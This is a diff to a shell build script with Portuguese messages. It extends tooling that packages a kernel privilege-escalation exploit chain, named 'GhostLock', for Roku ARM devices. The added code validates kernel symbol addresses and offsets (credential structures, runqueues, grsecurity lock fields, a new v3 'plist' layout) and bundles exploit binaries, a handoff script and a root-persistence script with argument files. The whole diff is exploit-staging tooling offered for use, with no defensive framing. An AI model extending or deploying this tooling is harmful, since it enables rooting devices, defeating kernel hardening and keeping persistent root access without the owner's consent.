@@ -66,6 +66,9 @@ validate_target_env() {
         split("_stext init_cred tcp_wmem_data __per_cpu_offset runqueues rq_curr rq_idle task_fs task_nsproxy task_real_cred task_cred fs_root mnt_namespace_root rb_erase current_chrooted page_offset task_size thread_size grsec_block grsec_lock", req, " ")
         split("_stext init_cred tcp_wmem_data __per_cpu_offset runqueues rb_erase current_chrooted", addr, " ")
         split("rq_curr rq_idle task_fs task_nsproxy task_real_cred task_cred fs_root mnt_namespace_root", small, " ")
+        split("_stext init_cred tcp_wmem_data tcp_wmem_orig __per_cpu_offset runqueues rq_curr rq_idle task_fs task_nsproxy task_real_cred task_cred page_offset task_size thread_size init_task init_fs init_nsproxy grsec_block grsec_lock", req3, " ")
+        split("_stext init_cred tcp_wmem_data tcp_wmem_orig __per_cpu_offset runqueues init_task init_fs init_nsproxy grsec_block grsec_lock", addr3, " ")
+        split("rq_curr rq_idle task_fs task_nsproxy task_real_cred task_cred", small3, " ")
         bad = 0; nflags = 0
     }
     {
@@ -78,7 +81,13 @@ validate_target_env() {
     }
     END {
         if (bad) exit 1
-        for (i in req) { k = req[i]; if (val[k] == "" || !hx(val[k])) { print "campo ausente/invalido: " k > "/dev/stderr"; exit 1 } }
+        gv = val["ghostlock_version"]
+        is_v3 = (gv == "3")
+        if (is_v3) {
+            for (i in req3) { k = req3[i]; if (val[k] == "" || !hx(val[k])) { print "campo ausente/invalido v3: " k > "/dev/stderr"; exit 1 } }
+        } else {
+            for (i in req) { k = req[i]; if (val[k] == "" || !hx(val[k])) { print "campo ausente/invalido: " k > "/dev/stderr"; exit 1 } }
+        }
         if (val["supported"] != "1") { print "supported!=1" > "/dev/stderr"; exit 1 }
         if (val["format"] != "1") { print "format!=1" > "/dev/stderr"; exit 1 }
         if (tolower(val["arch"]) !~ /arm/) { print "arch invalido" > "/dev/stderr"; exit 1 }
@@ -89,8 +98,13 @@ validate_target_env() {
         if (!(ts > 0 && ts <= po)) { print "task_size invalido" > "/dev/stderr"; exit 1 }
         if (!(th >= 4096 && th <= 65536)) { print "thread_size invalido" > "/dev/stderr"; exit 1 }
         t = th; while (t > 1) { if (t % 2 != 0) { print "thread_size nao potencia de 2" > "/dev/stderr"; exit 1 } t = int(t / 2) }
-        for (i in addr) { v = hexval(val[addr[i]]); if (!(v >= po && v < 4293918720)) { print "endereco fora da faixa: " addr[i] > "/dev/stderr"; exit 1 } }
-        for (i in small) { v = hexval(val[small[i]]); if (!(v > 0 && v < 8192)) { print "offset fora da faixa: " small[i] > "/dev/stderr"; exit 1 } }
+        if (is_v3) {
+            for (i in addr3) { v = hexval(val[addr3[i]]); if (!(v >= po && v < 4293918720)) { print "endereco v3 fora da faixa: " addr3[i] > "/dev/stderr"; exit 1 } }
+            for (i in small3) { v = hexval(val[small3[i]]); if (!(v > 0 && v < 8192)) { print "offset v3 fora da faixa: " small3[i] > "/dev/stderr"; exit 1 } }
+        } else {
+            for (i in addr) { v = hexval(val[addr[i]]); if (!(v >= po && v < 4293918720)) { print "endereco fora da faixa: " addr[i] > "/dev/stderr"; exit 1 } }
+            for (i in small) { v = hexval(val[small[i]]); if (!(v > 0 && v < 8192)) { print "offset fora da faixa: " small[i] > "/dev/stderr"; exit 1 } }
+        }
         block = hexval(val["grsec_block"]); lock = hexval(val["grsec_lock"])
         if (!(block >= po && block < 4293918720)) { print "grsec_block fora da faixa" > "/dev/stderr"; exit 1 }
         if (!(lock >= po && lock < 4293918720)) { print "grsec_lock fora da faixa" > "/dev/stderr"; exit 1 }
@@ -129,6 +143,13 @@ validate_target_env() {
             if (gv != "" && gv != "1") { print "legacy 15.0.4 exige ghostlock_version=1"; exit 1 }
             if (sm == "v2") { print "stamp_mode=v2 proibido no legacy 15.0.4"; exit 1 }
             for (i=1; i<=5; i++) if (val[req2[i]] != "") { print "campo v2 proibido no legacy 15.0.4: " req2[i]; exit 1 }
+        } else if (is_v3) {
+            if (val["ghost_buf"] != "" || val["panic_on_oops"] != "" || val["stamp_mode"] != "" || val["dance_mode"] != "" || val["stamp_iov"] != "" || val["stamp_shift"] != "") { print "campo v2/stamp proibido no GhostLock v3"; exit 1 }
+            if (val["plist_iov"] !~ /^[0-9]+$/ || val["plist_addr_off"] !~ /^[0-9]+$/ || val["plist_namelen"] !~ /^[0-9]+$/) { print "plist v3 ausente/invalido"; exit 1 }
+            pi = val["plist_iov"] + 0; pa = val["plist_addr_off"] + 0; pn = val["plist_namelen"] + 0
+            if (pi < 0 || pi > 8 || pa < 8 || pa > 16 || pn < ((16 - pa) + 4) || pa + pn > 40 || (12 - pa) < 0) { print "layout plist v3 invalido"; exit 1 }
+            if ((hexval(val["tcp_wmem_orig"]) % 4) != 0) { print "tcp_wmem_orig desalinhado"; exit 1 }
+            if (val["lock_optional"] != "0" && val["lock_optional"] != "1") { print "lock_optional invalido"; exit 1 }
         } else {
             if (gv != "2") { print "alvo nao-legacy exige ghostlock_version=2"; exit 1 }
             split("ghost_buf init_task init_fs init_nsproxy panic_on_oops", req2, " ")
@@ -241,28 +262,43 @@ build_bundle() {
         grep -qx 'ghostlock_version=1' "$out/appx/target.env" || die "target.env legacy sem ghostlock_version=1"
         ! grep -qE '^(ghost_buf|init_task|init_fs|init_nsproxy|panic_on_oops)=' "$out/appx/target.env" || die "target.env legacy com campos v2"
     else
-        grep -qx 'ghostlock_version=2' "$out/appx/target.env" || die "target.env nao-legacy sem ghostlock_version=2"
+        grep -Eq '^ghostlock_version=(2|3)$' "$out/appx/target.env" || die "target.env experimental sem ghostlock_version=2/3"
     fi
     if [ "$mode" = "portal161" ]; then
         grep -qx 'parsejson_uaf=patched' "$out/appx/target.env" || die "target.env portal sem parsejson_uaf=patched"
-        grep -qx 'stamp_mode=classic' "$out/appx/target.env" || die "target.env portal sem stamp_mode=classic"
-        grep -qx 'stamp_shift=0' "$out/appx/target.env" || die "target.env portal sem stamp_shift=0"
+        if grep -qx 'ghostlock_version=2' "$out/appx/target.env"; then
+            grep -qx 'stamp_mode=classic' "$out/appx/target.env" || die "target.env portal sem stamp_mode=classic"
+            grep -qx 'stamp_shift=0' "$out/appx/target.env" || die "target.env portal sem stamp_shift=0"
+        fi
         for rk in init_uts_ns task_comm_offset root_port; do
             grep -q "^${rk}=" "$out/appx/target.env" || die "target.env portal sem $rk"
         done
-        cp -f "$HERE/roku161_root_orch3.arm" "$out/appx/root_orch3" || die "root_orch3 ausente"
-        cp -f "$HERE/root_persist_after_portal.sh" "$out/appx/rootpersist_after.sh" || die "root_persist_after_portal.sh ausente"
-        cp -f "$HERE/../exploit/roku161/handoff.sh" "$out/appx/handoff.sh" || die "handoff.sh ausente"
-        printf 'miragem-roku161-handoff\n' > "$out/appx/handoff.marker"
         _ev() { sed -n "s/^$1=//p" "$out/appx/target.env" | head -n 1 | tr -d ' \r\n'; }
+        _glv="$(_ev ghostlock_version)"
         _pcpu="$(_ev __per_cpu_offset)"
         [ -n "$_pcpu" ] || die "target.env sem __per_cpu_offset"
         pcpu_read=$(printf '0x%x' $(( _pcpu - 4 ))) || die "falha pcpu_read"
         _vrq="$(_ev v_rq)"; [ -n "$_vrq" ] || _vrq=0x0
-        printf '%s %s %s %s %s %s %s %s %s %s %s %s %s %s %s\n' \
-            "$(_ev init_nsproxy)" "$(_ev init_cred)" "$(_ev init_fs)" "$(_ev init_uts_ns)" "$(_ev panic_on_oops)" "$_vrq" \
-            "$(_ev runqueues)" "$pcpu_read" "$(_ev rq_curr)" "$(_ev init_task)" "$(_ev task_fs)" "$(_ev task_real_cred)" \
-            "$(_ev task_cred)" "$(_ev task_comm_offset)" "$(_ev root_port)" > "$out/appx/root_orch3.args" || die "falha root_orch3.args"
+        if [ "$_glv" = "3" ]; then
+            cp -f "$HERE/roku161_root_orch3_v3.arm" "$out/appx/root_orch3" || die "root_orch3_v3 ausente"
+            for _pf in plist_iov plist_addr_off plist_namelen init_nsproxy init_cred init_fs init_uts_ns runqueues rq_curr init_task task_fs task_real_cred task_cred task_comm_offset root_port kernel build; do
+                [ -n "$(_ev "$_pf")" ] || die "target.env v3 sem $_pf"
+            done
+            printf '%s %s %s %s %s %s %s %s %s %s %s %s %s %s %s %s %s %s %s\n' \
+                "$(_ev plist_iov)" "$(_ev plist_addr_off)" "$(_ev plist_namelen)" \
+                "$(_ev init_nsproxy)" "$(_ev init_cred)" "$(_ev init_fs)" "$(_ev init_uts_ns)" "$_vrq" \
+                "$(_ev runqueues)" "$pcpu_read" "$(_ev rq_curr)" "$(_ev init_task)" "$(_ev task_fs)" "$(_ev task_real_cred)" \
+                "$(_ev task_cred)" "$(_ev task_comm_offset)" "$(_ev root_port)" "$(_ev kernel)" "$(_ev build)" > "$out/appx/root_orch3.args" || die "falha root_orch3_v3.args"
+        else
+            cp -f "$HERE/roku161_root_orch3.arm" "$out/appx/root_orch3" || die "root_orch3 ausente"
+            printf '%s %s %s %s %s %s %s %s %s %s %s %s %s %s %s\n' \
+                "$(_ev init_nsproxy)" "$(_ev init_cred)" "$(_ev init_fs)" "$(_ev init_uts_ns)" "$(_ev panic_on_oops)" "$_vrq" \
+                "$(_ev runqueues)" "$pcpu_read" "$(_ev rq_curr)" "$(_ev init_task)" "$(_ev task_fs)" "$(_ev task_real_cred)" \
+                "$(_ev task_cred)" "$(_ev task_comm_offset)" "$(_ev root_port)" > "$out/appx/root_orch3.args" || die "falha root_orch3.args"
+        fi
+        cp -f "$HERE/root_persist_after_portal.sh" "$out/appx/rootpersist_after.sh" || die "root_persist_after_portal.sh ausente"
+        cp -f "$HERE/../exploit/roku161/handoff.sh" "$out/appx/handoff.sh" || die "handoff.sh ausente"
+        printf 'miragem-roku161-handoff\n' > "$out/appx/handoff.marker"
         chmod 755 "$out/appx/root_orch3" "$out/appx/rootpersist_after.sh" "$out/appx/handoff.sh"
         chmod 644 "$out/appx/handoff.marker" "$out/appx/root_orch3.args"
     fi
